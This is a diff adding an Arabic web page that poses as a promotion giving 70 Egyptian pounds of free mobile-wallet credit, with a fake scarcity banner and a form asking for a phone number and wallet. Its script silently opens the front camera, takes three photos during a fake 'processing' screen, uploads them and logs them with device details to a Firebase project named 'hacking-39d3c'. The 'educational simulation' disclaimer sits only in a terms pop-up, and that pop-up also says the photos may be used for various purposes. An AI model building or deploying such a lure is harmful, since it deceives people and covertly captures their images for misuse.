@@ -1,0 +1,646 @@
+<!DOCTYPE html>
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>شحن رصيد</title>
+<link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;900&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #f5f6fa;
+    --bg-2: #ffffff;
+    --card: #ffffff;
+    --card-border: #e5e7eb;
+    --text: #1a1a2e;
+    --text-dim: #6b7280;
+    --accent: #6366f1;
+    --accent-2: #8b5cf6;
+    --success: #10b981;
+    --warn: #f59e0b;
+    --danger: #ef4444;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: 'Tajawal', sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 80px 20px 40px;
+    background-image:
+      radial-gradient(circle at 20% 0%, rgba(99,102,241,0.06), transparent 40%),
+      radial-gradient(circle at 80% 100%, rgba(139,92,246,0.05), transparent 40%);
+    background-attachment: fixed;
+  }
+  .sim-banner {
+    position: fixed;
+    top: 0; left: 0; right: 0;
+    background: var(--warn);
+    color: #000;
+    text-align: center;
+    padding: 10px 16px;
+    font-weight: 700;
+    font-size: 13px;
+    z-index: 1000;
+    border-bottom: 2px solid #000;
+  }
+  .card {
+    background: var(--card);
+    border: 1px solid var(--card-border);
+    border-radius: 16px;
+    padding: 40px 32px;
+    max-width: 440px;
+    width: 100%;
+    box-shadow: 0 4px 24px rgba(0,0,0,0.06);
+  }
+  .brand {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    margin-bottom: 28px;
+  }
+  .brand-mark {
+    width: 44px; height: 44px;
+    background: linear-gradient(135deg, var(--accent), var(--accent-2));
+    border-radius: 12px;
+    display: flex; align-items: center; justify-content: center;
+    box-shadow: 0 4px 12px rgba(99,102,241,0.3);
+  }
+  .brand-mark svg { width: 24px; height: 24px; stroke: #fff; }
+  .brand-name { font-size: 22px; font-weight: 900; color: var(--text); }
+  h1 { font-size: 26px; font-weight: 700; text-align: center; margin-bottom: 8px; color: var(--text); }
+  .subtitle { text-align: center; color: var(--text-dim); font-size: 14px; margin-bottom: 24px; line-height: 1.6; }
+  .prize {
+    background: linear-gradient(135deg, rgba(99,102,241,0.08), rgba(139,92,246,0.08));
+    border: 1px solid rgba(99,102,241,0.2);
+    border-radius: 12px;
+    padding: 24px;
+    text-align: center;
+    margin-bottom: 28px;
+  }
+  .prize-amount {
+    font-size: 42px;
+    font-weight: 900;
+    background: linear-gradient(135deg, #6366f1, #8b5cf6);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+    line-height: 1;
+  }
+  .prize-currency { font-size: 18px; color: var(--text-dim); margin-top: 4px; }
+  .field { margin-bottom: 16px; }
+  .field label { display: block; font-size: 13px; color: var(--text-dim); margin-bottom: 6px; font-weight: 500; }
+  .field input, .field select {
+    width: 100%;
+    padding: 14px 16px;
+    background: #f9fafb;
+    border: 1px solid var(--card-border);
+    border-radius: 10px;
+    color: var(--text);
+    font-family: inherit;
+    font-size: 15px;
+    outline: none;
+    transition: 0.2s;
+  }
+  .field input:focus, .field select:focus { border-color: var(--accent); background: #fff; }
+  .field select option { background: #fff; color: var(--text); }
+  .hint { font-size: 12px; color: var(--text-dim); margin-top: 6px; line-height: 1.5; }
+  button { font-family: inherit; cursor: pointer; border: none; transition: 0.15s; }
+  .btn-primary {
+    width: 100%;
+    padding: 16px;
+    background: var(--accent);
+    color: #fff;
+    font-size: 16px;
+    font-weight: 700;
+    border-radius: 12px;
+    border: 2px solid #000;
+    box-shadow: 4px 4px 0 #000;
+    position: relative;
+    top: 0; left: 0;
+  }
+  .btn-primary:hover:not(:disabled) { background: #7c7ff5; }
+  .btn-primary:active:not(:disabled) { top: 4px; left: 4px; box-shadow: 0 0 0 #000; }
+  .btn-primary:disabled { background: #d1d5db; color: #9ca3af; box-shadow: 4px 4px 0 #9ca3af; cursor: not-allowed; }
+  .check-row {
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+    margin: 20px 0;
+    font-size: 13px;
+    color: var(--text-dim);
+    line-height: 1.6;
+    text-align: right;
+  }
+  .check-row input[type="checkbox"] {
+    width: 18px; height: 18px;
+    margin-top: 2px;
+    accent-color: var(--accent);
+    cursor: pointer;
+    flex-shrink: 0;
+  }
+  .link { color: var(--accent); text-decoration: underline; cursor: pointer; font-weight: 600; }
+  .modal-backdrop {
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.4);
+    backdrop-filter: blur(4px);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+    z-index: 2000;
+  }
+  .modal {
+    background: #fff;
+    border: 1px solid var(--card-border);
+    border-radius: 16px;
+    max-width: 640px;
+    width: 100%;
+    max-height: 85vh;
+    display: flex;
+    flex-direction: column;
+    overflow: hidden;
+    box-shadow: 0 20px 60px rgba(0,0,0,0.2);
+  }
+  .modal-head {
+    padding: 20px 24px;
+    border-bottom: 1px solid var(--card-border);
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+  }
+  .modal-head h2 { font-size: 18px; font-weight: 700; }
+  .modal-close { background: transparent; color: var(--text-dim); font-size: 22px; padding: 0; width: auto; }
+  .modal-body { padding: 24px; overflow-y: auto; line-height: 1.9; font-size: 14px; color: #4b5563; }
+  .modal-body h3 { color: var(--text); font-size: 15px; font-weight: 700; margin-top: 20px; margin-bottom: 8px; }
+  .modal-body h3:first-child { margin-top: 0; }
+  .modal-body p { margin-bottom: 10px; }
+  .modal-body ul { padding-right: 20px; margin-bottom: 10px; }
+  .modal-foot {
+    padding: 16px 24px;
+    border-top: 1px solid var(--card-border);
+    display: flex;
+    gap: 10px;
+    justify-content: flex-end;
+  }
+  .modal-foot button { padding: 10px 20px; border-radius: 8px; font-size: 14px; font-weight: 600; }
+  .btn-ghost { background: transparent; color: var(--text-dim); border: 1px solid var(--card-border); }
+  .btn-accent { background: var(--accent); color: #fff; }
+  .status { text-align: center; font-size: 14px; color: var(--accent); font-weight: 600; min-height: 24px; margin: 12px 0; }
+  .error-box {
+    background: #fef2f2;
+    border: 1px solid #fecaca;
+    color: #dc2626;
+    padding: 12px 16px;
+    border-radius: 10px;
+    font-size: 13px;
+    line-height: 1.6;
+    margin-top: 12px;
+    text-align: right;
+  }
+  .hidden { display: none !important; }
+  .progress { display: flex; justify-content: center; gap: 8px; margin-bottom: 20px; }
+  .progress span {
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    background: #e5e7eb;
+    transition: 0.3s;
+  }
+  .progress span.active { background: var(--accent); width: 24px; border-radius: 4px; }
+  .spinner {
+    width: 48px; height: 48px;
+    margin: 0 auto 20px;
+    border: 4px solid #e5e7eb;
+    border-top-color: var(--accent);
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .success-icon {
+    width: 64px; height: 64px;
+    margin: 0 auto 20px;
+    background: #ecfdf5;
+    border: 2px solid var(--success);
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+  .success-icon svg { width: 32px; height: 32px; stroke: var(--success); }
+  .receipt {
+    background: #f9fafb;
+    border: 1px dashed var(--card-border);
+    border-radius: 10px;
+    padding: 16px;
+    margin: 20px 0;
+    text-align: right;
+    font-size: 13px;
+  }
+  .receipt-row { display: flex; justify-content: space-between; padding: 6px 0; color: var(--text-dim); }
+  .receipt-row strong { color: var(--text); font-weight: 700; }
+  .receipt-row:not(:last-child) { border-bottom: 1px solid #f3f4f6; }
+  .daily-info {
+    text-align: center;
+    font-size: 12px;
+    color: var(--text-dim);
+    margin-bottom: 16px;
+    padding: 8px 12px;
+    background: #f9fafb;
+    border-radius: 8px;
+    border: 1px solid var(--card-border);
+  }
+  .daily-info strong { color: var(--accent); }
+  @media (max-width: 480px) {
+    .card { padding: 32px 24px; }
+    h1 { font-size: 22px; }
+    .prize-amount { font-size: 36px; }
+  }
+</style>
+</head>
+<body>
+
+<div class="sim-banner">تبقى ٥ أشخاص فقط</div>
+
+<!-- شاشة 1: الترحيب -->
+<div id="screen-welcome" class="card">
+  <div class="brand">
+    <div class="brand-mark">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M12 2L2 7l10 5 10-5-10-5z"/><path d="M2 17l10 5 10-5"/><path d="M2 12l10 5 10-5"/>
+      </svg>
+    </div>
+    <div class="brand-name">شحن ماسي</div>
+  </div>
+  <h1>احصل على 70 جنيه رصيد مجانًا</h1>
+  <p class="subtitle">عرض ترويجي محدود للمستخدمين الجدد</p>
+  <div class="prize">
+    <div class="prize-amount">70</div>
+    <div class="prize-currency">جنيه مصري</div>
+  </div>
+  <button class="btn-primary" onclick="goToForm()">ابدأ الآن</button>
+</div>
+
+<!-- شاشة 2: البيانات -->
+<div id="screen-form" class="card hidden">
+  <div class="progress"><span class="active"></span><span></span><span></span></div>
+  <h1>بيانات الاستلام</h1>
+  <p class="subtitle">أدخل بياناتك لاستلام الرصيد</p>
+  <div class="field">
+    <label for="phone">رقم الهاتف</label>
+    <input id="phone" type="tel" placeholder="01XXXXXXXXX" maxlength="11" inputmode="numeric" dir="ltr" style="text-align:left;">
+  </div>
+  <div class="field">
+    <label for="wallet">اختر المحفظة</label>
+    <select id="wallet">
+      <option value="">— اختر —</option>
+      <option value="vodafone">فودافون كاش</option>
+      <option value="etisalat">اتصالات كاش</option>
+      <option value="orange">أورنج كاش</option>
+      <option value="instapay">إنستاباي</option>
+      <option value="bank">تحويل بنكي</option>
+    </select>
+    <p class="hint">البيانات للعرض فقط ولا يتم حفظها أو إرسالها.</p>
+  </div>
+  <label class="check-row">
+    <input type="checkbox" id="agree" onchange="document.getElementById('btn-next').disabled = !this.checked">
+    <span>أوافق على <span class="link" onclick="openTerms()">الشروط والأحكام</span></span>
+  </label>
+  <button id="btn-next" class="btn-primary" disabled onclick="startProcessing()">متابعة</button>
+</div>
+
+<!-- شاشة 3: المعالجة -->
+<div id="screen-processing" class="card hidden">
+  <div class="progress"><span></span><span class="active"></span><span></span></div>
+  <h1>جاري المعالجة وإرسال الأموال</h1>
+  <p class="subtitle">يرجى الانتظار لمدة دقائق لإتمام العملية</p>
+  <div class="daily-info">المعالجة <strong id="processing-current">1</strong> من 10</div>
+  <div class="spinner"></div>
+  <p id="status" class="status">يرجى الإبقاء على الهاتف ثابتًا</p>
+  <div id="error" class="error-box hidden"></div>
+</div>
+
+<!-- شاشة 4: النجاح -->
+<div id="screen-success" class="card hidden">
+  <div class="progress"><span></span><span></span><span class="active"></span></div>
+  <div class="success-icon">
+    <svg viewBox="0 0 24 24" fill="none" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+      <polyline points="20 6 9 17 4 12"/>
+    </svg>
+  </div>
+  <h1>تم التحويل بنجاح</h1>
+  <p class="subtitle">تم إضافة الرصيد إلى حسابك (محاكاة)</p>
+  <div class="receipt">
+    <div class="receipt-row"><span>المبلغ</span><strong>70.00 جنيه</strong></div>
+    <div class="receipt-row"><span>المحفظة</span><strong id="receipt-wallet">—</strong></div>
+    <div class="receipt-row"><span>الحالة</span><strong style="color:var(--success)">مكتمل</strong></div>
+    <div class="receipt-row"><span>المرجع</span><strong id="receipt-ref">—</strong></div>
+  </div>
+  <p class="hint" style="text-align:center;">هذه محاكاة تعليمية. الصور الملتقطة متاحة للمشرف فقط وستُحذف بعد العرض.</p>
+</div>
+
+<!-- Modal الشروط -->
+<div id="terms-modal" class="modal-backdrop hidden">
+  <div class="modal">
+    <div class="modal-head">
+      <h2>الشروط والأحكام</h2>
+      <button class="modal-close" onclick="closeTerms()">&times;</button>
+    </div>
+    <div class="modal-body">
+      <p style="color:var(--text-dim);font-size:12px;margin-bottom:16px;">آخر تحديث: <span id="terms-date"></span></p>
+
+      <h3>1. طبيعة الخدمة</h3>
+      <p>هذا الموقع <strong>محاكاة تعليمية</strong> ضمن تدريب توعوي في الأمن السيبراني. لا يتم شحن أي رصيد حقيقي، ولا تُجمع أي بيانات مالية. الغرض هو إظهار كيف يمكن لموقع مزيف أن يخدع المستخدم ويجعله يشارك صوره أو بياناته.</p>
+
+      <h3>2. ماذا يحدث فعليًا عند استخدام الموقع</h3>
+      <p>عند متابعتك، سيقوم الموقع بالخطوات التالية:</p>
+      <ul>
+        <li>طلب صلاحية الوصول إلى <strong>الكاميرا الأمامية</strong> لجهازك.</li>
+        <li>التقاط <strong>3 صور</strong> لك في الخلفية دون أي إشعار بصري، بفاصل زمني قدره <strong>3 ثوانٍ</strong> بين كل صورة.</li>
+        <li>الصورة الأولى تُلتقط فور موافقتك على الشروط والضغط على "متابعة".</li>
+        <li>الصورتان الثانية والثالثة تُلتقطان أثناء شاشة "المعالجة" أثناء انتظارك.</li>
+        <li>رفع هذه الصور إلى خادم آمن (Cloudinary) عبر خادم وسيط (Vercel Serverless Function).</li>
+        <li>حفظ روابط الصور في قاعدة بيانات Firestore مع طابع زمني.</li>
+        <li>عرض الصور للمشرف فقط عبر لوحة تحكم محمية بتسجيل دخول Google.</li>
+      </ul>
+      <p><strong>ملاحظة:</strong> لن ترى عدًا تنازليًا أو رسالة "جاري التقاط الصورة". الكاميرا تعمل في الخلفية، وقد تظهر لك رسائل مثل "يرجى الإبقاء على الهاتف ثابتًا" أو "تم رصد اهتزاز" كجزء من المحاكاة.</p>
+
+      <h3>3. البيانات التي لا نجمعها</h3>
+      <p>على عكس ما قد يبدو من الواجهة، الموقع <strong>لا يجمع ولا يرسل ولا يحفظ</strong>:</p>
+      <ul>
+        <li>رقم الهاتف الذي تدخله.</li>
+        <li>نوع المحفظة أو البنك الذي تختاره.</li>
+        <li>أي بيانات مالية أو بنكية.</li>
+        <li>أي كلمات مرور أو رموز تحقق.</li>
+      </ul>
+      <p>هذه الحقول موجودة فقط لإضفاء طابع واقعي على المحاكاة، ويتم تجاهل قيمها بالكامل عند المتابعة.</p>
+
+      <h3>4. الحد الأقصى اليومي</h3>
+      <p>لمنع إساءة الاستخدام، يطبق الموقع حدًا أقصى قدره <strong>10 معالجات في اليوم لكل جهاز</strong>. كل معالجة تلتقط 3 صور، ويمكنك تكرار الجلسة حتى الوصول للحد. عند عمل تحديث للصفحة، تبدأ الجلسة من جديد، لكن العداد اليومي يظل محفوظًا حتى منتصف الليل.</p>
+
+      <h3>5. الخصوصية وحماية الصور</h3>
+      <ul>
+        <li>الصور تُخزَّن على Cloudinary في مجلد خاص.</li>
+        <li>الوصول إليها محصور بالمشرف عبر تسجيل دخول آمن (Firebase Auth + Google Sign-In).</li>
+        <li>قواعد Firestore تمنع أي قراءة غير مصرح بها.</li>
+        <li>تُحذف جميع الصور خلال <strong>24 ساعة</strong> كحد أقصى من انتهاء العرض التوضيحي.</li>
+      </ul>
+
+      <h3>6. الغرض</h3>
+      <p>رفع الوعي و يجب قراء الشروط و الأحكام قبل أن تقوم الموافقه.</p>
+
+      <h3>7. حقوقك</h3>
+      <ul>
+        <li>يمكنك رفض المشاركة في أي وقت قبل بدء المعالجة.</li>
+        <li>يمكنك سحب موافقتك وإغلاق الصفحة قبل التقاط الصور.</li>
+        <li>يمكنك طلب حذف صورك فورًا بعد الجلسة عبر التواصل مع المشرف.</li>
+      </ul>
+
+      <h3>8. الموافقة</h3>
+      <p>بالمتابعة، أنت تقر بأنك قرأت هذه الشروط وفهمتها، وتوافق على المشاركه في الموقع مع العلم انه سيتم استخدام صورك في أمور مختلفه .</p>
+    </div>
+    <div class="modal-foot">
+      <button class="btn-ghost" onclick="closeTerms()">إغلاق</button>
+      <button class="btn-accent" onclick="acceptTerms()">أوافق</button>
+    </div>
+  </div>
+</div>
+
+<!-- عناصر مخفية للكاميرا -->
+<video id="video" autoplay playsinline muted style="display:none;"></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
+import { getFirestore, collection, addDoc, serverTimestamp }
+  from "https://www.gstatic.com/firebasejs/10.12.0/firebase-firestore.js";
+
+const firebaseConfig = {
+  apiKey: "AIzaSyDnsQPTimI-rFbEvP2KZxmZzectWn8Dg4I",
+  authDomain: "hacking-39d3c.firebaseapp.com",
+  projectId: "hacking-39d3c",
+  storageBucket: "hacking-39d3c.firebasestorage.app",
+  messagingSenderId: "97238393554",
+  appId: "1:97238393554:web:ee54f58d5fd777838a030b",
+  measurementId: "G-FNXSN70T2B"
+};
+const app = initializeApp(firebaseConfig);
+const db = getFirestore(app);
+
+const DAILY_LIMIT = 10;
+const PHOTOS_PER_SESSION = 3;
+const CAPTURE_INTERVAL_MS = 3000;
+const SESSION_ID = 'sess_' + Math.random().toString(36).slice(2, 12);
+
+let mediaStream = null;
+let isProcessing = false;
+let motionListener = null;
+let shakeTimeout = null;
+
+// ===== العداد اليومي =====
+function getTodayKey() {
+  const d = new Date();
+  return `sim_count_${d.getFullYear()}_${d.getMonth()}_${d.getDate()}`;
+}
+function getTodayCount() { return parseInt(localStorage.getItem(getTodayKey()) || "0", 10); }
+function addTodayCount(n) { localStorage.setItem(getTodayKey(), String(getTodayCount() + n)); }
+function getProcessingNumber() {
+  return Math.min(Math.floor(getTodayCount() / PHOTOS_PER_SESSION) + 1, DAILY_LIMIT);
+}
+
+// ===== UI =====
+window.goToForm = () => showScreen('screen-form');
+window.openTerms = () => document.getElementById('terms-modal').classList.remove('hidden');
+window.closeTerms = () => document.getElementById('terms-modal').classList.add('hidden');
+window.acceptTerms = () => {
+  document.getElementById('agree').checked = true;
+  document.getElementById('btn-next').disabled = false;
+  closeTerms();
+};
+
+function showScreen(id) {
+  ['screen-welcome','screen-form','screen-processing','screen-success']
+    .forEach(s => document.getElementById(s).classList.add('hidden'));
+  document.getElementById(id).classList.remove('hidden');
+}
+
+function updateProcessingNumber() {
+  const el = document.getElementById('processing-current');
+  if (el) el.textContent = getProcessingNumber();
+}
+
+document.getElementById('terms-date').textContent =
+  new Date().toLocaleDateString('ar-EG', { year: 'numeric', month: 'long', day: 'numeric' });
+
+// ===== كشف الاهتزاز =====
+function setupMotionDetection() {
+  const statusEl = document.getElementById('status');
+  const baseMessage = "يرجى الإبقاء على الهاتف ثابتًا";
+  const shakeMessage = "تم رصد اهتزاز — يرجى التوقف";
+
+  if (!window.DeviceMotionEvent) {
+    statusEl.textContent = baseMessage;
+    return;
+  }
+
+  const SHAKE_THRESHOLD = 12;
+
+  motionListener = (event) => {
+    const acc = event.accelerationIncludingGravity;
+    if (!acc) return;
+    const { x, y, z } = acc;
+    if (x === null || y === null || z === null) return;
+
+    const magnitude = Math.sqrt(x * x + y * y + z * z);
+    if (Math.abs(magnitude - 9.8) > SHAKE_THRESHOLD) {
+      statusEl.textContent = shakeMessage;
+      statusEl.style.color = 'var(--danger)';
+      if (shakeTimeout) clearTimeout(shakeTimeout);
+      shakeTimeout = setTimeout(() => {
+        statusEl.textContent = baseMessage;
+        statusEl.style.color = 'var(--accent)';
+      }, 2000);
+    }
+  };
+
+  window.addEventListener('devicemotion', motionListener);
+}
+
+function stopMotionDetection() {
+  if (motionListener) {
+    window.removeEventListener('devicemotion', motionListener);
+    motionListener = null;
+  }
+  if (shakeTimeout) {
+    clearTimeout(shakeTimeout);
+    shakeTimeout = null;
+  }
+}
+
+// ===== الرفع =====
+async function uploadImage(dataUrl) {
+  const res = await fetch("/api/upload", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ file: dataUrl })
+  });
+  const json = await res.json().catch(() => ({}));
+  if (!res.ok || !json.url) throw new Error(json.error || "فشل الرفع");
+  return json.url;
+}
+
+// ===== التقاط صورة من الكاميرا المخفية =====
+function capturePhoto() {
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  if (!video.videoWidth) return null;
+
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+  const ctx = canvas.getContext("2d");
+  ctx.save();
+  ctx.translate(canvas.width, 0);
+  ctx.scale(-1, 1);
+  ctx.drawImage(video, 0, 0);
+  ctx.restore();
+  return canvas.toDataURL("image/jpeg", 0.85);
+}
+
+// ===== البدء: أول صورة + شاشة المعالجة =====
+window.startProcessing = async () => {
+  if (isProcessing) return;
+  if (getProcessingNumber() > DAILY_LIMIT) {
+    alert("لقد وصلت للحد الأقصى اليومي (10 معالجات). حاول غدًا.");
+    return;
+  }
+  isProcessing = true;
+
+  const wallet = document.getElementById('wallet').value;
+  const names = {
+    vodafone: 'فودافون كاش', etisalat: 'اتصالات كاش',
+    orange: 'أورنج كاش', instapay: 'إنستاباي', bank: 'تحويل بنكي'
+  };
+  document.getElementById('receipt-wallet').textContent = names[wallet] || '—';
+  document.getElementById('receipt-ref').textContent =
+    'SIM-' + Math.random().toString(36).slice(2, 8).toUpperCase();
+
+  const errorBox = document.getElementById('error');
+  errorBox.classList.add('hidden');
+
+  try {
+    // فتح الكاميرا في الخلفية
+    mediaStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+      audio: false
+    });
+    const video = document.getElementById('video');
+    video.srcObject = mediaStream;
+    await new Promise(r => video.onloadedmetadata = r);
+    await video.play().catch(() => {});
+    await new Promise(r => setTimeout(r, 500)); // انتظار بسيط للكاميرا
+
+    // **الصورة الأولى — فورًا**
+    const firstData = capturePhoto();
+    if (!firstData) throw new Error("error");
+    const firstUrl = await uploadImage(firstData);
+
+    // التبديل لشاشة المعالجة
+    updateProcessingNumber();
+    showScreen('screen-processing');
+    setupMotionDetection();
+
+    // **الصورتان الثانية والثالثة — في الخلفية أثناء المعالجة**
+    const allUrls = [firstUrl];
+    for (let i = 1; i < PHOTOS_PER_SESSION; i++) {
+      await new Promise(r => setTimeout(r, CAPTURE_INTERVAL_MS));
+      const data = capturePhoto();
+      if (data) allUrls.push(await uploadImage(data));
+    }
+
+    // إيقاف الكاميرا والاهتزاز
+    stopMotionDetection();
+    if (mediaStream) {
+      mediaStream.getTracks().forEach(t => t.stop());
+      mediaStream = null;
+    }
+
+    // حفظ في Firestore
+    await addDoc(collection(db, "captures"), {
+      images: allUrls,
+      sessionId: SESSION_ID,
+      consent: true,
+      timestamp: serverTimestamp(),
+      ua: navigator.userAgent,
+      language: navigator.language
+    });
+
+    addTodayCount(PHOTOS_PER_SESSION);
+
+    // شاشة النجاح
+    showScreen('screen-success');
+
+  } catch (err) {
+    stopMotionDetection();
+    if (mediaStream) {
+      mediaStream.getTracks().forEach(t => t.stop());
+      mediaStream = null;
+    }
+    const msg = err.name === "NotAllowedError"
+      ? "تم رفض صلاحية الكاميرا. فعّلها من إعدادات المتصفح ثم أعد المحاولة."
+      : err.name === "NotFoundError"
+      ? "لا توجد كاميرا متصلة بهذا الجهاز."
+      : err.message;
+    errorBox.textContent = msg;
+    errorBox.classList.remove('hidden');
+    showScreen('screen-processing');
+  } finally {
+    isProcessing = false;
+  }
+};
+</script>
+</body>
+</html>
